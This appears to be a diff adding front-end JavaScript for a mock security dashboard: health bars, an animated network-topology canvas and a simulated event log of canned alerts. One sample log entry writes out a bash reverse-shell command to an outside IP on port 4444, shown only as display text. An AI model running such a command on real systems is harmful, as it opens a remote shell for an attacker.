+health.forEach(h=>{healthEl.innerHTML+=`<div class="prog-row"><div class="prog-label"><span>${h.label}</span><span style="color:${h.color};font-family:var(--font-mono)">${h.pct}%</span></div><div class="prog-bar-track"><div class="prog-bar-fill" style="width:0%;background:${h.color}" data-w="${h.pct}%"></div></div></div>`;});
+setTimeout(()=>document.querySelectorAll('.prog-bar-fill').forEach(b=>b.style.width=b.dataset.w),700);
+
+// NETWORK TOPOLOGY
+(function(){
+  const cv=document.getElementById('net');
+  const ctx=cv.getContext('2d');
+  const nodes=[
+    {x:.5, y:.12,label:'GATEWAY',   color:'#00d4ff',r:10},
+    {x:.2, y:.42,label:'FIREWALL',  color:'#00ff88',r:8},
+    {x:.8, y:.42,label:'DMZ',       color:'#ffcc00',r:8},
+    {x:.12,y:.76,label:'CORP-LAN',  color:'#00d4ff',r:7},
+    {x:.45,y:.76,label:'DC-01',     color:'#00ff88',r:7},
+    {x:.78,y:.76,label:'WEBSERVERS',color:'#ff7700',r:7},
+    {x:.5, y:.48,label:'IDS/IPS',   color:'#00ff88',r:6},
+  ];
+  const edges=[[0,1],[0,2],[1,3],[1,4],[1,6],[2,5],[6,4]];
+  function draw(){
+    const W=cv.offsetWidth||280;cv.width=W;cv.height=200;
+    ctx.clearRect(0,0,W,200);
+    edges.forEach(([a,b])=>{
+      const na=nodes[a],nb=nodes[b];
+      ctx.beginPath();ctx.moveTo(na.x*W,na.y*200);ctx.lineTo(nb.x*W,nb.y*200);
+      ctx.strokeStyle='rgba(13,42,58,1)';ctx.lineWidth=1.5;ctx.stroke();
+    });
+    const t=(Date.now()%2000)/2000;
+    const [ea,eb]=edges[Math.floor(Date.now()/2000)%edges.length];
+    const pna=nodes[ea],pnb=nodes[eb];
+    ctx.beginPath();
+    ctx.arc(pna.x*W+(pnb.x*W-pna.x*W)*t,pna.y*200+(pnb.y*200-pna.y*200)*t,3,0,Math.PI*2);
+    ctx.fillStyle='#00d4ff';ctx.shadowColor='#00d4ff';ctx.shadowBlur=8;ctx.fill();ctx.shadowBlur=0;
+    nodes.forEach(n=>{
+      ctx.beginPath();ctx.arc(n.x*W,n.y*200,n.r,0,Math.PI*2);
+      ctx.fillStyle=n.color+'22';ctx.strokeStyle=n.color;ctx.lineWidth=1.5;ctx.fill();ctx.stroke();
+      ctx.fillStyle=n.color;ctx.font=`bold 8px 'Share Tech Mono'`;ctx.textAlign='center';
+      ctx.fillText(n.label,n.x*W,n.y*200+n.r+9);
+    });
+  }
+  setInterval(draw,30);
+})();
+
+// EVENT LOG
+const logEntries=[
+  ['ok',  'sshd[1234]: Accepted publickey for svcaccount from 10.0.1.5'],
+  ['err', 'sshd[1235]: Failed password for root from 45.33.32.156 (attempt 48)'],
+  ['warn','kernel: possible SYN flood on port 443'],
+  ['ok',  'firewall: BLOCKED 45.33.32.156:4444 → 10.0.1.45:445'],
+  ['err', 'auditd: execve "/bin/bash -i >& /dev/tcp/185.220.101.34/4444"'],
+  ['warn','snort[2]: ALERT ET SCAN Nmap scripting engine UA'],
+  ['ok',  'iptables: DROP IN=eth0 SRC=91.108.4.102 DPT=22'],
+  ['err', 'samba: ALERT write to sensitive path /etc/passwd'],
+  ['warn','clamav: Trojan.GenericKD.46678956 FOUND in /tmp/update.exe'],
+  ['ok',  'fail2ban: Ban 185.220.101.34'],
+];
+const logEl=document.getElementById('event-log');
+function addLog(entry){
+  const[type,msg]=entry;
+  const div=document.createElement('div');div.className='log-line';
+  div.innerHTML=`<span class="ts">[${ts()}]</span><span class="${type}">${msg}</span>`;
+  logEl.insertBefore(div,logEl.firstChild);
+  if(logEl.children.length>30)logEl.removeChild(logEl.lastChild);
+}
+logEntries.forEach((e,i)=>setTimeout(()=>addLog(e),i*300+1000));
+setInterval(()=>addLog(logEntries[Math.floor(Math.random()*logEntries.length)]),4000);
+</script>
+</body>
+</html>
